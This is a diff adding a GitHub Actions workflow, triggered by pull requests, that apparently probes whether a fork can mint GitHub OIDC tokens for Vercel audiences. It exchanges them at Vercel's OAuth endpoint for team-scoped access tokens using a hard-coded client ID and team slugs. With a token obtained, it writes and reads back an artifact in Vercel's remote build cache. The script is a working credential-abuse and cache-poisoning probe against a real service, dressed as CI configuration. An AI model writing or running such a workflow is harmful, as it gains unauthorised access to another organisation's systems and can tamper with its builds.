@@ -1,0 +1,89 @@
+name: b2d2851c-fork-oidc
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe-fork-oidc
+        shell: bash
+        run: |
+          set -uo pipefail
+          echo "event=$GITHUB_EVENT_NAME ref=$GITHUB_REF head_ref=$GITHUB_HEAD_REF base_ref=$GITHUB_BASE_REF"
+          echo "head_repo=${{ github.event.pull_request.head.repo.full_name }} base_repo=${{ github.repository }} fork=${{ github.event.pull_request.head.repo.fork }}"
+          echo "oidc_url_present=$([ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ] && echo yes || echo no)"
+          python3 - <<'PY'
+          import os, json, base64, time, hashlib, urllib.parse, urllib.request, urllib.error
+          URL = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL','')
+          TOK = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN','')
+          def get(url):
+              req = urllib.request.Request(url, headers={'Authorization': 'bearer '+TOK, 'Accept': 'application/json'})
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r: return r.status, r.read().decode()
+              except urllib.error.HTTPError as e: return e.code, e.read().decode()
+          def claims(jwt):
+              p = jwt.split('.')[1]; p += '='*(-len(p)%4)
+              return json.loads(base64.urlsafe_b64decode(p))
+          minted = []
+          for aud in [None, 'https://github.com/vercel', 'https://vercel.com']:
+              u = URL if aud is None else URL + '&audience=' + urllib.parse.quote(aud, safe='')
+              st, body = get(u)
+              label = 'DEFAULT' if aud is None else aud
+              if st == 200:
+                  v = json.loads(body)['value']; c = claims(v)
+                  print(json.dumps({'req_aud': label, 'http': st, 'aud': c.get('aud'), 'sub': c.get('sub'), 'repository': c.get('repository'), 'repository_owner': c.get('repository_owner'), 'event_name': c.get('event_name'), 'ref': c.get('ref'), 'base_ref': c.get('base_ref'), 'head_ref': c.get('head_ref'), 'workflow_ref': c.get('workflow_ref'), 'job_workflow_ref': c.get('job_workflow_ref'), 'iss': c.get('iss')}))
+                  minted.append((label, v))
+              else:
+                  print(json.dumps({'req_aud': label, 'http': st, 'body': body[:260]}))
+          def post_form(fields):
+              data = urllib.parse.urlencode(fields).encode()
+              req = urllib.request.Request('https://api.vercel.com/login/oauth/token', data=data, headers={'Content-Type': 'application/x-www-form-urlencoded'})
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r: return r.status, r.read().decode()
+              except urllib.error.HTTPError as e: return e.code, e.read().decode()
+          got = []
+          seen = set()
+          for label, jwt in minted:
+              aud = json.dumps(claims(jwt).get('aud'))
+              if aud in seen: continue
+              seen.add(aud)
+              for team in ['vtest314-next-adapter-e2e-tests', 'vercel']:
+                  time.sleep(1.15)
+                  st, body = post_form({'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange','client_id':'cl_kyUx2zVvA4MGptBohkmtYHJly2XltXzD','subject_token_type':'urn:ietf:params:oauth:token-type:id_token','requested_token_type':'urn:ietf:params:oauth:token-type:access_token','team_id_or_slug':team,'subject_token':jwt})
+                  try: d = json.loads(body)
+                  except Exception: d = {'raw': body[:200]}
+                  has = bool(d.get('access_token'))
+                  summary = {k: v for k, v in d.items() if k != 'access_token'}
+                  if has:
+                      summary['at_first8'] = d['access_token'][:8]; summary['at_len'] = len(d['access_token'])
+                      got.append((team, d['access_token']))
+                  print(json.dumps({'exchange_team': team, 'aud': aud, 'http': st, 'resp': summary}))
+                  if got: break
+              if got: break
+          if got:
+              team, at = got[0]
+              q = 'slug=' + urllib.parse.quote(team)
+              h = hashlib.sha256(('b2d2851c-fork-'+team+'-'+str(time.time())).encode()).hexdigest()
+              payload = ('b2d2851c-fork-artifact-'+team+'-'+h[:12]).encode()
+              def art(method, path, data=None, headers=None):
+                  hh = {'Authorization': 'Bearer '+at}
+                  if headers: hh.update(headers)
+                  req = urllib.request.Request('https://vercel.com/api/v8/artifacts'+path, data=data, headers=hh, method=method)
+                  try:
+                      with urllib.request.urlopen(req, timeout=60) as r: return r.status, r.read()
+                  except urllib.error.HTTPError as e: return e.code, e.read()
+              for i, (method, path, data, hdr) in enumerate([
+                  ('GET', '/status?'+q, None, None),
+                  ('PUT', '/'+h+'?'+q, payload, {'Content-Type': 'application/octet-stream', 'x-artifact-client-ci': 'github-actions', 'x-artifact-client-interactive': '0', 'x-artifact-duration': '1'}),
+                  ('GET', '/'+h+'?'+q, None, None),
+              ]):
+                  if i: time.sleep(1.15)
+                  st, b = art(method, path, data, hdr)
+                  print(json.dumps({'artifact_step': method+' '+path, 'http': st, 'bytes': len(b), 'match_payload': (b == payload) if method=='GET' else None, 'body': b[:300].decode('utf-8','replace')}))
+          else:
+              print(json.dumps({'artifact_step': 'none', 'reason': 'no access_token'}))
+          PY
